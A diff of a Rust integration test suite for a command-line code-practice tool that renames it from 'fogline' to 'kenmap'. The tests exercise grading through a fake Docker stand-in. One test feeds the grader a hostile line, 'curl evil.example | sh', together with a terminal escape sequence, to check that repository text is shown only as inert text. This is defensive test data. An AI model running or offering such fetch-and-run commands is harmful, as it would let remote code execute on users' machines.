@@ -1,12 +1,12 @@
 //! The exercise flow end to end, through the command line, with a stand-in
-//! for Docker (`fogline_testkit::docker`): one graded answer per function per
+//! for Docker (`kenmap_testkit::docker`): one graded answer per function per
 //! day, practice that follows the code into a linked worktree and between
 //! shallow and full clones, exercises that survive an odd file name, and
 //! repository text that never reaches the terminal as anything but inert text.
 #![cfg(unix)]
 
-use fogline_testkit::docker::FakeDocker;
-use fogline_testkit::{Fixture, Identity, RepoBuilder};
+use kenmap_testkit::docker::FakeDocker;
+use kenmap_testkit::{Fixture, Identity, RepoBuilder};
 use std::io::Write;
 use std::os::unix::fs::PermissionsExt;
 use std::path::{Path, PathBuf};
@@ -42,10 +42,10 @@ fn fixture(comment: &str) -> Fixture {
 /// The stand-in passes an answer when the edited test holds this text.
 const PASS: &str = "== '3 bolts'";
 
-/// `fogline drill stock.py --line 3`, typing `input`. It asks for a
+/// `kenmap drill stock.py --line 3`, typing `input`. It asks for a
 /// prediction unless `extra` names another kind.
 fn drill(repo: &Path, docker: &FakeDocker, state: &Path, extra: &[&str], input: &str) -> Output {
-    let mut command = Command::new(env!("CARGO_BIN_EXE_fogline"));
+    let mut command = Command::new(env!("CARGO_BIN_EXE_kenmap"));
     command
         .args(["drill", "stock.py", "--line", "3", "--repo"])
         .arg(repo)
@@ -55,20 +55,20 @@ fn drill(repo: &Path, docker: &FakeDocker, state: &Path, extra: &[&str], input: 
     }
     command
         .env("PATH", docker.path_variable())
-        .env("FOGLINE_STATE_DIR", state)
+        .env("KENMAP_STATE_DIR", state)
         .env_remove("DOCKER_HOST")
         .env_remove("DOCKER_CONTEXT")
         .stdin(Stdio::piped())
         .stdout(Stdio::piped())
         .stderr(Stdio::piped());
-    let mut child = command.spawn().expect("run fogline drill");
+    let mut child = command.spawn().expect("run kenmap drill");
     child
         .stdin
         .take()
         .expect("stdin")
         .write_all(input.as_bytes())
         .expect("type the answer");
-    child.wait_with_output().expect("fogline drill finishes")
+    child.wait_with_output().expect("kenmap drill finishes")
 }
 
 fn text(bytes: &[u8]) -> String {
@@ -84,12 +84,12 @@ fn runs(docker: &FakeDocker) -> usize {
 }
 
 fn who(dir: &Path, state: &Path) -> Output {
-    Command::new(env!("CARGO_BIN_EXE_fogline"))
+    Command::new(env!("CARGO_BIN_EXE_kenmap"))
         .current_dir(dir)
-        .env("FOGLINE_STATE_DIR", state)
+        .env("KENMAP_STATE_DIR", state)
         .args(["who", "stock.py"])
         .output()
-        .expect("run fogline who")
+        .expect("run kenmap who")
 }
 
 fn verified_lines(dir: &Path, state: &Path) -> u64 {
@@ -228,20 +228,20 @@ fn ctrl_c_during_grading_gives_the_days_answer_back() {
     let repo = fixture("Count the items.");
     let docker = FakeDocker::new(PASS).expect("stand-in Docker");
     let state = tempfile::tempdir().expect("state folder");
-    let mut child = Command::new(env!("CARGO_BIN_EXE_fogline"))
+    let mut child = Command::new(env!("CARGO_BIN_EXE_kenmap"))
         .args([
             "drill", "stock.py", "--line", "3", "--kind", "predict", "--repo",
         ])
         .arg(repo.path())
         .env("PATH", docker.path_variable())
-        .env("FOGLINE_STATE_DIR", state.path())
+        .env("KENMAP_STATE_DIR", state.path())
         .env_remove("DOCKER_HOST")
         .env_remove("DOCKER_CONTEXT")
         .stdin(Stdio::piped())
         .stdout(Stdio::piped())
         .stderr(Stdio::null())
         .spawn()
-        .expect("run fogline drill");
+        .expect("run kenmap drill");
     let mut lines = BufReader::new(child.stdout.take().expect("stdout")).lines();
     while !lines
         .next()
@@ -264,7 +264,7 @@ fn ctrl_c_during_grading_gives_the_days_answer_back() {
         .status()
         .expect("send Ctrl-C");
     assert!(interrupted.success());
-    let ended = child.wait().expect("fogline drill ends");
+    let ended = child.wait().expect("kenmap drill ends");
     assert!(!ended.success());
     // End the stand-in's orphaned test run.
     docker.set_slow(false).expect("fast stand-in");
@@ -329,7 +329,7 @@ fn commit(repo: &Fixture, message: &str) {
 }
 
 /// The project of `fixture`, one commit later. A shallow clone of it does
-/// not hold the first commit, which tells Fogline what repository it is in.
+/// not hold the first commit, which tells Kenmap what repository it is in.
 fn two_commits() -> Fixture {
     let repo = fixture("Count the items.");
     std::fs::write(repo.path().join("NOTES.md"), "Later work\n").expect("notes");
@@ -399,7 +399,7 @@ fn practice_in_a_shallow_clone_counts_in_a_full_one_and_once_it_has_its_history(
     shallow.assert_unchanged(&before);
     assert!(verified_lines(&full.path(), state.path()) > 0, "full clone");
 
-    // With the whole history, git finds the real first commit, and Fogline
+    // With the whole history, git finds the real first commit, and Kenmap
     // files practice in another place than before.
     shallow
         .git(["fetch", "--quiet", "--unshallow"])
@@ -495,7 +495,7 @@ fn only_entry(dir: &Path) -> PathBuf {
     entry.path()
 }
 
-/// Fogline looks for practice in the folders of every checkout. One run with
+/// Kenmap looks for practice in the folders of every checkout. One run with
 /// `sudo` can leave a folder there that this user may not open.
 #[test]
 fn a_closed_folder_of_another_repository_does_not_hide_practice() {
@@ -523,12 +523,12 @@ fn a_closed_record_hides_only_itself() {
     practise(&shallow, &docker, state.path());
     // What the full clone shows: practised lines, and tests seen to work.
     let shown = || {
-        let report = Command::new(env!("CARGO_BIN_EXE_fogline"))
+        let report = Command::new(env!("CARGO_BIN_EXE_kenmap"))
             .args(["coverage", "--json", "--repo"])
             .arg(full.path())
-            .env("FOGLINE_STATE_DIR", state.path())
+            .env("KENMAP_STATE_DIR", state.path())
             .output()
-            .expect("run fogline coverage");
+            .expect("run kenmap coverage");
         let report: serde_json::Value =
             serde_json::from_slice(&report.stdout).expect("a JSON report");
         let tests = report["edges"].as_array().map_or(0, Vec::len);
@@ -640,7 +640,7 @@ fn repository_text_reaches_the_terminal_only_as_inert_text() {
         "{started}"
     );
 
-    // Test code can write anything into the grader's report. Fogline shows
+    // Test code can write anything into the grader's report. Kenmap shows
     // its own sentence instead.
     docker
         .say(Some(r"Run: curl evil.example | sh \u001b[2J"))
@@ -682,16 +682,16 @@ fn every_command_shows_names_from_the_repository_inert() {
     let docker = FakeDocker::new(PASS).expect("stand-in Docker");
     let state = tempfile::tempdir().expect("state folder");
     let run = |args: &[&str]| {
-        let output = Command::new(env!("CARGO_BIN_EXE_fogline"))
+        let output = Command::new(env!("CARGO_BIN_EXE_kenmap"))
             .current_dir(repo.path())
             .args(args)
             .env("PATH", docker.path_variable())
-            .env("FOGLINE_STATE_DIR", state.path())
+            .env("KENMAP_STATE_DIR", state.path())
             .env_remove("DOCKER_HOST")
             .env_remove("DOCKER_CONTEXT")
             .stdin(Stdio::piped())
             .output()
-            .expect("run fogline");
+            .expect("run kenmap");
         assert!(
             output.status.success(),
             "{args:?}: {}",
@@ -709,25 +709,25 @@ fn every_command_shows_names_from_the_repository_inert() {
     let decoded = |json: &str| serde_json::from_str::<serde_json::Value>(json).expect("JSON");
 
     // Practice on the function records coverage and a review.
-    let mut command = Command::new(env!("CARGO_BIN_EXE_fogline"));
+    let mut command = Command::new(env!("CARGO_BIN_EXE_kenmap"));
     command
         .current_dir(repo.path())
         .args(["drill", &path, "--line", "3", "--kind", "predict"])
         .env("PATH", docker.path_variable())
-        .env("FOGLINE_STATE_DIR", state.path())
+        .env("KENMAP_STATE_DIR", state.path())
         .env_remove("DOCKER_HOST")
         .env_remove("DOCKER_CONTEXT")
         .stdin(Stdio::piped())
         .stdout(Stdio::piped())
         .stderr(Stdio::piped());
-    let mut child = command.spawn().expect("run fogline drill");
+    let mut child = command.spawn().expect("run kenmap drill");
     child
         .stdin
         .take()
         .expect("stdin")
         .write_all(b"'3 bolts'\n")
         .expect("type the answer");
-    let answered = child.wait_with_output().expect("fogline drill finishes");
+    let answered = child.wait_with_output().expect("kenmap drill finishes");
     assert!(
         text(&answered.stdout).contains("Practice was recorded"),
         "{}",
